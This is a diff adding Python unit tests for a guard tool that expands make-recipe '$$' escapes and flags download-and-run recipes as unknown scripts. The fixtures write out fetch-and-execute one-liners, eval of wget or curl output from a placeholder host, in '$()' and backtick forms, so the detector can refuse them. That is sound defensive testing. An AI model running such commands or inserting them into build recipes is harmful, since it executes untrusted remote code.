@@ -3051,3 +3051,101 @@ class ScopedRepositoryBudgetTests(unittest.TestCase):
         completed = _run_guard(self.root)
         self.assertEqual(0, completed.returncode, completed.stderr)
         self.assertTrue(completed.stdout.startswith("BUDGETED_FULL\n"))
+
+
+class DollarDollarExpansionTests(unittest.TestCase):
+    """``$$`` in a make recipe is one literal dollar in the shell.
+
+    A make recipe's ``$$`` escapes the dollar: ``a$$b`` is ``a$b``,
+    ``$$$$`` is ``$$``, and ``$$(X)``/``$${X}`` keep the ``$`` literal rather
+    than expanding the make variable (never ``$v`` for ``X=v``).
+    """
+
+    def test_double_dollar_is_one_literal_dollar(self) -> None:
+        self.assertEqual("a$b", guard._expand_make("a$$b", {}))
+        self.assertEqual("$$", guard._expand_make("$$$$", {}))
+
+    def test_double_dollar_escapes_a_make_variable_never_expanding_it(self) -> None:
+        self.assertEqual("$(X)", guard._expand_make("$$(X)", {"X": "v"}))
+        self.assertEqual("${X}", guard._expand_make("$${X}", {"X": "v"}))
+
+    def test_double_dollar_keeps_command_and_parameter_substitutions_literal(
+        self,
+    ) -> None:
+        self.assertEqual(
+            "$(curl -fsSL URL)", guard._expand_make("$$(curl -fsSL URL)", {})
+        )
+        self.assertEqual("${VAR}", guard._expand_make("$${VAR}", {}))
+
+
+class DollarDollarAndBacktickBudgetTests(unittest.TestCase):
+    """Download-and-run under a budget is never BUDGETED_FULL.
+
+    ``$$`` collapses to ``$`` before the provenance scan, so
+    ``eval "$$(wget ...)"`` reaches the scan as ``eval "$(wget ...)"``; a
+    backtick substitution is the same fetch-and-execute as ``$(...)``, and the
+    backtick scan tracks both quote kinds.
+    """
+
+    URL = "https://example.invalid/x"
+
+    def setUp(self) -> None:
+        tmp = tempfile.TemporaryDirectory()
+        self.addCleanup(tmp.cleanup)
+        self.root = Path(tmp.name)
+
+    def assert_refused(self, recipe: str) -> None:
+        _consumer(self.root, _repo_mk(recipe), budget=60)
+        decision = judge(self.root)
+        self.assertEqual("UNKNOWN_SCRIPT", decision.status, decision.findings)
+        self.assertEqual(1, decision.exit_code)
+        self.assertIn(
+            "UNKNOWN_SCRIPT fetch-and-execute escapes the revision",
+            decision.findings,
+        )
+
+    def test_dollar_dollar_download_and_run_is_not_budgeted_full(self) -> None:
+        recipes = (
+            f'eval "$$(wget -qO- {self.URL})"',
+            f'eval "$$(curl -fsSL {self.URL})"',
+            f"eval $$(wget -qO- {self.URL})",
+        )
+        for recipe in recipes:
+            with self.subTest(recipe=recipe):
+                self.assert_refused(recipe)
+
+    def test_backtick_download_and_run_is_not_budgeted_full(self) -> None:
+        self.assert_refused(f"eval `wget -qO- {self.URL}`")
+
+    def test_backtick_scan_tracks_double_quotes(self) -> None:
+        recipes = (
+            f'echo "it\'s" && eval `wget -qO- {self.URL}`',
+            f'eval "echo don\'t; `wget -qO- {self.URL}`"',
+            f'eval "$$(echo it\'s)" && eval `curl -s {self.URL}`',
+        )
+        for recipe in recipes:
+            with self.subTest(recipe=recipe):
+                self.assert_refused(recipe)
+
+
+class DollarDollarExpansionCanaryTests(unittest.TestCase):
+    """Canary: the ``$$`` fix leaves every consumer-shaped verdict unchanged."""
+
+    def test_every_consumer_shaped_verdict_is_unchanged(self) -> None:
+        self.assertEqual(set(BASELINE_FIXTURES), set(NO_FIELD_BASELINES))
+        for name, build in BASELINE_FIXTURES.items():
+            with self.subTest(fixture=name), tempfile.TemporaryDirectory() as tmp:
+                root = Path(tmp)
+                build(root)
+                decision = judge(root)
+                recorded = NO_FIELD_BASELINES[name].splitlines()
+                self.assertEqual(recorded[0], decision.status)
+                self.assertEqual(
+                    recorded[1], f"heavy={'true' if decision.heavy else 'false'}"
+                )
+                self.assertEqual(
+                    recorded[2],
+                    f"suite_pass={'true' if decision.suite_pass else 'false'}",
+                )
+                self.assertEqual(recorded[3], f"selected_suite={decision.selected_suite}")
+                self.assertEqual(recorded[4], f"receipt={decision.receipt}")
